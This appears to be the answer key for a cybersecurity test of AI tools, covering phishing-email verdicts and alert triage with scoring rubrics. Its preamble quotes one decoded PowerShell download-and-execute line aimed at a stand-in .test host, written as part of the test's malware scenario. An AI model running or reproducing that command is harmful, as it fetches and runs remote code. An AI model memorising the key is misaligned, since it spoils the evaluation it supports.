@@ -1,0 +1,56 @@
+AI Hustle World cybersecurity test, 15 November 2026: answer key (written before any tool was run)
+
+Made up and searched on 15 Nov 2026 with no real match: Parcelwise, Merrowvale Bank (Harbourline was dropped: too close to the real HarborOne Bank), plus the Thistlecombe names checked in earlier tests. All domains use the reserved .test domain. IP addresses are from the ranges reserved for documentation (198.51.100.0/24, 203.0.113.0/24) or private (10.x). Sort codes use the unused 00 range. The encoded PowerShell decodes to IEX (New-Object Net.WebClient).DownloadString('http://cdn-update.test/u.ps1'). 13 May 2026 is a Wednesday (the scanner's day).
+
+## Task 1: 12 emails, safe or phishing (18 points)
+
+| # | Verdict | Main red flags (phishing) / why it's safe |
+|---|---|---|
+| 1 | Safe | Real supplier domain, all checks pass, normal invoice |
+| 2 | Phishing (payment fraud) | Lookalike domain ferrowmill-payments.test, DMARC none, Reply-To differs, bank details change with deadline |
+| 3 | Safe | Real domain, all checks pass; urgent and a bit muddled but asks to pay "to the account on the invoices as usual" |
+| 4 | Phishing (credential) | Lookalike domain thistlecombe-help.test, sent via a bulk relay, SPF softfail, DMARC fail, asks for current password |
+| 5 | Safe | Internal, all checks pass, link is to the internal intranet; "verify" is about figures |
+| 6 | Phishing (thread hijack) | Lookalike kestlebrigde.test (letters swapped) even though SPF, DKIM and DMARC all pass for that domain; quotes the real thread; bank change |
+| 7 | Safe | Supplier newsletter, all checks pass, no payment or login request |
+| 8 | Phishing (fee scam) | Domain isn't the courier's, SPF and DMARC fail, small fee, 24-hour deadline |
+| 9 | Safe | Real supplier, all checks pass, confirmation only |
+| 10 | Phishing (CEO fraud) | Director's name on a free-mail address, gift cards, secrecy, urgency, can't take calls; all checks pass for freemail.test |
+| 11 | Safe | Bank, all checks pass, no links, tells you to type the address yourself |
+| 12 | Phishing (spoof) | Shows the real supplier's address but SPF, DKIM and DMARC all fail; Reply-To is a free-mail address; HTML attachment "opens in your browser" |
+
+1 point per correct verdict (12). 1 point per phishing email where the answer names its main red flag (6). Record: false alarms on 3, 5 and 7 (the urgent, the "verify" and the marketing email); whether email 6's passing checks are noticed.
+
+Rule-only baseline (quarantine anything with DMARC fail or none): catches 2, 4, 8 and 12; misses 6 and 10; no false alarms. 4 of 6.
+
+## Task 2: 18 alerts, triage (10 points)
+
+Incident 1, account takeover of jonah.ferrandine: A05 (9 MFA pushes denied, from an anonymising proxy), A06 (approved on the 10th: MFA fatigue), A07 (impossible travel), A08 (Low severity, but a forwarding rule for 'invoice' and 'payment' to a free-mail address), A16 (214 Finance files downloaded from the same proxy). A01 (he reported the CEO-fraud email) and A02 (normal sign-in) are context.
+
+Incident 2, malware on BAKE-PC-07: A10 (Word started hidden encoded PowerShell that downloads a script), A11 (Low: first-seen domain cdn-update.test, the one in the command), A12 (unsigned program set to run every 30 minutes: persistence). A18 is the same lure document on BAKE-PC-04, blocked, no execution: same campaign, lower risk.
+
+Harmless or expected: A03 (Critical, but the EICAR antivirus test file, quarantined, IT ticket), A04 (High, but the weekly scheduled scanner), A09, A13, A15 (policy issue only), A17. A14 (High) is blocked internet noise on port 3389; worth checking RDP isn't exposed, not an incident.
+
+| # | Check |
+|---|---|
+| 1 | A05, A06 and A07 grouped as one account-compromise incident |
+| 2 | A08 (the Low-severity forwarding rule) included in that incident |
+| 3 | A16 (mass download from the same address) included in that incident |
+| 4 | A10, A11 and A12 grouped as one malware incident |
+| 5 | A18 linked to the same lure / campaign |
+| 6 | Both incidents ranked above everything else |
+| 7 | A03 recognised as a harmless antivirus test |
+| 8 | A04 recognised as the scheduled scanner |
+| 9 | Nothing invented (no malware family, IPs, users or events not in the log; doesn't say A18 ran) |
+| 10 | First three actions for the top incident contain it: for incident 1, end sessions / reset password and MFA, remove the forwarding rule, block or review the address and check what was sent or downloaded; for incident 2, isolate the PC, remove the task and file, reset the user's credentials |
+
+## Method
+
+Each tool runs each task twice, in separate new chats, to check consistency. Scores for both runs are reported.
+
+## Articles this test feeds (5)
+
+- ai-phishing-detection: task 1
+- ai-analyzes-malware-vulnerabilities-security-alerts, ai-soc-agents-explained: task 2
+- ai-cybersecurity-explained: both
+- best-ai-cybersecurity-tools: both, with a plain note that the enterprise tools on the list offer demos only and weren't tested
